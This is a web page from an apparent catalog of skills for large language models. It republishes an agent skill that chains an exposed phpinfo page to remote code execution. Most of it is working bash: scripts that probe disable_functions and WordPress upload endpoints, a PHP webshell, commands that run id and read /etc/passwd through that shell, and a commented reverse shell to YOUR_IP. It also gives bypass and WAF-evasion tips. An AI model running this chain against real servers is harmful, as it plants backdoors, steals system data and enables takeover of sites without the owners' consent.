@@ -1,0 +1,162 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Chain phpinfo to RCE via exec check when info.php exposed.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>PHPInfo → RCE Chain Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>PHPInfo → RCE Chain Skill</h1>
+<p class="lede">Chain phpinfo to RCE via exec check when info.php exposed.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-phpinfo-to-rce-60645ce566/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-phpinfo-to-rce-60645ce566-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/phpinfo-to-rce/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/phpinfo-to-rce/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Evaluate exposed <code>phpinfo()</code> pages for configuration disclosure and the prerequisites of a separate execution path. Enabled process functions do not create RCE without an authorized code or file-execution primitive.</p><h4>When to Use</h4><ul><li><code>source-leak-hunt</code> flags a target with <code>info.php</code> or <code>phpinfo.php</code> exposed.</li><li>You need to confirm whether RCE is possible before investing in upload vectors.</li><li>Building an attack chain that requires code execution.</li><li>Target has a file upload path (open registration + XMLRPC, contact form, profile image, etc.).</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl.</li><li>Confirmed exposed phpinfo page (HTTP 200, contains &quot;PHP Version&quot;).</li><li>For RCE: a file upload vector on the same host (XMLRPC with credentials, open registration, contact form, etc.).</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Step 1: Fetch phpinfo and check for exec restrictions
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://TARGET/info.php&quot; | grep -i &quot;disable_functions&quot;
+
+# Step 2: If ONLY pcntl_* is disabled, all exec functions are available
+# Step 3: Find upload vector and deliver webshell</code></pre><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Check</th><th scope="col" style="text-align:left">What to Look For</th><th scope="col" style="text-align:left">Implication</th></tr></thead><tbody><tr><td style="text-align:left"><code>disable_functions</code></td><td style="text-align:left">Only <code>pcntl_alarm,pcntl_fork,...</code></td><td style="text-align:left">All exec available — RCE possible</td></tr><tr><td style="text-align:left"><code>disable_functions</code></td><td style="text-align:left"><code>exec,system,passthru,shell_exec,popen,proc_open</code></td><td style="text-align:left">Exec blocked — need bypass</td></tr><tr><td style="text-align:left"><code>allow_url_fopen</code></td><td style="text-align:left">On</td><td style="text-align:left">Remote file inclusion possible</td></tr><tr><td style="text-align:left"><code>allow_url_include</code></td><td style="text-align:left">On</td><td style="text-align:left">RFI directly possible</td></tr><tr><td style="text-align:left"><code>open_basedir</code></td><td style="text-align:left">Not set or <code>/var/www:/tmp</code></td><td style="text-align:left">Wide file access</td></tr><tr><td style="text-align:left"><code>display_errors</code></td><td style="text-align:left">On</td><td style="text-align:left">Error-based information disclosure</td></tr><tr><td style="text-align:left"><code>DOCUMENT_ROOT</code></td><td style="text-align:left"><code>/var/www/html</code> or custom</td><td style="text-align:left">Know where webshell lands</td></tr><tr><td style="text-align:left"><code>SERVER_ADMIN</code></td><td style="text-align:left">Email address</td><td style="text-align:left">Contact for social engineering</td></tr><tr><td style="text-align:left"><code>_SERVER[&quot;REMOTE_ADDR&quot;]</code></td><td style="text-align:left">Shows YOUR IP (if behind proxy)</td><td style="text-align:left">WAF/CDN detection</td></tr><tr><td style="text-align:left">PHP version</td><td style="text-align:left">&lt; 7.4</td><td style="text-align:left">EOL — more unpatched CVEs</td></tr></tbody></table></div><h4>Procedure</h4><h5>Step 1 — Fetch and Analyze PHPInfo</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+# Full phpinfo dump
+curl -sk --max-time 15 --connect-timeout 10 &quot;https://$TARGET/info.php&quot; &gt; /tmp/phpinfo_$TARGET.html
+curl -sk --max-time 15 --connect-timeout 10 &quot;https://$TARGET/phpinfo.php&quot; &gt;&gt; /tmp/phpinfo_$TARGET.html 2&gt;/dev/null
+
+# Check if phpinfo is real (not SPA catch-all)
+if ! grep -q &quot;PHP Version&quot; /tmp/phpinfo_$TARGET.html; then
+  echo &quot;[-] Not a real phpinfo page&quot;
+  exit 1
+fi
+
+echo &quot;[+] PHPInfo confirmed on $TARGET&quot;
+echo &quot;&quot;
+
+# Extract critical directives
+echo &quot;=== PHP Version ===&quot;
+grep -Eo &#x27;PHP Version &lt;.*?&gt;[^&lt;]+&#x27; /tmp/phpinfo_$TARGET.html | head -1
+
+echo &quot;&quot;
+echo &quot;=== disable_functions ===&quot;
+DISABLED=$(grep -A1 &#x27;disable_functions&#x27; /tmp/phpinfo_$TARGET.html | grep -Eo &#x27;&gt;(local|master).*?&lt;&#x27; | sed &#x27;s/[&lt;&gt;]//g&#x27;)
+echo &quot;$DISABLED&quot;
+
+echo &quot;&quot;
+echo &quot;=== Exec Functions Available? ===&quot;
+if echo &quot;$DISABLED&quot; | grep -qE &#x27;exec|system|passthru|shell_exec|popen|proc_open&#x27;; then
+  echo &quot;[-] Exec functions ARE disabled — RCE blocked via standard methods&quot;
+else
+  echo &quot;[+] Exec functions NOT disabled — RCE POSSIBLE!&quot;
+  echo &quot;[+] Available: exec, system, passthru, shell_exec, popen, proc_open&quot;
+fi
+
+echo &quot;&quot;
+echo &quot;=== Other Critical Settings ===&quot;
+grep -E &#x27;(allow_url_fopen|allow_url_include|open_basedir|display_errors|DOCUMENT_ROOT|SERVER_ADMIN|upload_max_filesize|post_max_size)&#x27; /tmp/phpinfo_$TARGET.html | \
+  sed &#x27;s/&lt;[^&gt;]*&gt;//g&#x27; | sed &#x27;s/\s\+/ /g&#x27; | sort -u</code></pre><h5>Step 2 — Assess RCE Viability</h5><pre><code class="language-bash"># Decision matrix:
+# 1. Exec functions NOT disabled → RCE possible with ANY upload vector
+# 2. Exec functions disabled → Check for bypass techniques:
+#    - LD_PRELOAD bypass (if putenv() not disabled)
+#    - FFI bypass (PHP 7.4+ with FFI enabled)
+#    - proc_open bypass (sometimes missed in disable_functions)
+#    - mail() + sendmail_path abuse
+
+# Quick check for LD_PRELOAD bypass viability
+if ! echo &quot;$DISABLED&quot; | grep -q &quot;putenv&quot;; then
+  echo &quot;[+] putenv() available — LD_PRELOAD bypass possible&quot;
+fi
+
+# Quick check for FFI bypass
+if grep -q &quot;FFI&quot; /tmp/phpinfo_$TARGET.html &amp;&amp; ! echo &quot;$DISABLED&quot; | grep -q &quot;FFI&quot;; then
+  echo &quot;[+] FFI enabled — FFI bypass possible (PHP 7.4+)&quot;
+fi</code></pre><h5>Step 3 — Find Upload Vector</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+echo &quot;[*] Searching for upload vectors on $TARGET...&quot;
+
+# Check WordPress open registration
+REG=$(curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/wp-login.php?action=register&quot; | grep -o &#x27;user_login&#x27;)
+[[ -n &quot;$REG&quot; ]] &amp;&amp; echo &quot;[+] Open WP registration — can upload via XMLRPC wp.uploadFile&quot;
+
+# Check XMLRPC with wp.uploadFile
+XMLRPC_METHODS=$(curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://$TARGET/xmlrpc.php&quot; \
+  -H &quot;Content-Type: text/xml&quot; \
+  -d &#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;methodCall&gt;&lt;methodName&gt;system.listMethods&lt;/methodName&gt;&lt;/methodCall&gt;&#x27; \
+  | grep -o &#x27;wp.uploadFile&#x27;)
+[[ -n &quot;$XMLRPC_METHODS&quot; ]] &amp;&amp; echo &quot;[+] XMLRPC wp.uploadFile available&quot;
+
+# Check for contact form file upload
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/contact&quot; | grep -iE &#x27;type=.file|enctype=.multipart&#x27; &amp;&amp; \
+  echo &quot;[+] Contact form with file upload&quot;
+
+# Check Elementor upload (if plugin present)
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/wp-json/elementor/v1/globals&quot; | grep -q &quot;elementor&quot; &amp;&amp; \
+  echo &quot;[+] Elementor detected — check for upload endpoints&quot;
+
+# Check Gravity Forms
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/wp-json/gf/v2/forms&quot; | grep -q &quot;id&quot; &amp;&amp; \
+  echo &quot;[+] Gravity Forms detected — check for file upload fields&quot;</code></pre><h5>Step 4 — Deliver Webshell</h5><p>If upload vector found (e.g., XMLRPC + open registration):</p><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+# Generate simple PHP webshell
+cat &gt; /tmp/ws.php &lt;&lt; &#x27;EOF&#x27;
+&lt;?php
+$c = $_REQUEST[&#x27;c&#x27;];
+if($c) { system($c); } else { echo &quot;&lt;!-- OK --&gt;&quot;; }
+?&gt;
+EOF
+
+# If XMLRPC wp.uploadFile is available (see xmlrpc-exploitation skill for full flow):
+# 1. Register user via open registration
+# 2. Upload webshell via XMLRPC
+# 3. Access at /wp-content/uploads/YYYY/MM/ws.php?c=id
+
+echo &quot;[*] Webshell ready at /tmp/ws.php&quot;
+echo &quot;[*] Use xmlrpc-exploitation skill for the full upload chain&quot;
+echo &quot;[*] Or adapt to the specific upload vector found above&quot;</code></pre><h5>Step 5 — Verify RCE</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+WEBSHELL_URL=&quot;$2&quot;  # e.g., https://TARGET/wp-content/uploads/2026/06/ws.php
+
+# Test command execution
+curl --max-time 30 --connect-timeout 10 -sk &quot;$WEBSHELL_URL?c=id&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;$WEBSHELL_URL?c=uname -a&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;$WEBSHELL_URL?c=cat /etc/passwd | head -5&quot;
+
+# Establish reverse shell (if outbound connections allowed)
+# On your listener: nc -lvnp 4444
+# curl -sk &quot;$WEBSHELL_URL?c=bash -c &#x27;bash -i &gt;%26 /dev/tcp/YOUR_IP/4444 0&gt;%261&#x27;&quot;</code></pre><h4>Pitfalls</h4><ul><li><strong>phpinfo behind WAF:</strong> Cloudflare may cache phpinfo or block certain paths. Try <code>/test.php</code>, <code>/php_info.php</code>, <code>/info.php?1</code>.</li><li><strong>disable<em>functions bypass complexity:</strong> LD</em>PRELOAD bypass requires compiling a .so file matching the target&#x27;s architecture and libc. FFI bypass requires PHP 7.4+ and <code>FFI::cdef()</code> not in disable_functions.</li><li><strong>Upload path discovery:</strong> WordPress stores uploads in <code>/wp-content/uploads/YYYY/MM/</code>. Some hosts change this via <code>UPLOADS</code> constant (check phpinfo).</li><li><strong>Webshell blocked by WAF:</strong> If the host has mod_security or a WAF, the PHP webshell may be blocked on access. Try alternative extensions (.phtml, .php5, .pht) or obfuscated payloads.</li></ul><h4>Verification</h4><ul><li>PHPInfo MUST be real (contains &quot;PHP Version&quot; text, not SPA catch-all).</li><li><code>disable_functions</code> analysis MUST confirm at least one exec function is available.</li><li>Uploaded webshell MUST return <code>id</code> or <code>whoami</code> output proving code execution.</li><li>Document the full chain: phpinfo → disable_functions analysis → upload vector → webshell → RCE.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/phpinfo-to-rce">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>phpinfo-to-rce</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 9fb36e9ae4539576bea9bb5a9503dcb880db388208cd90bdc157a0517f34e83b</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
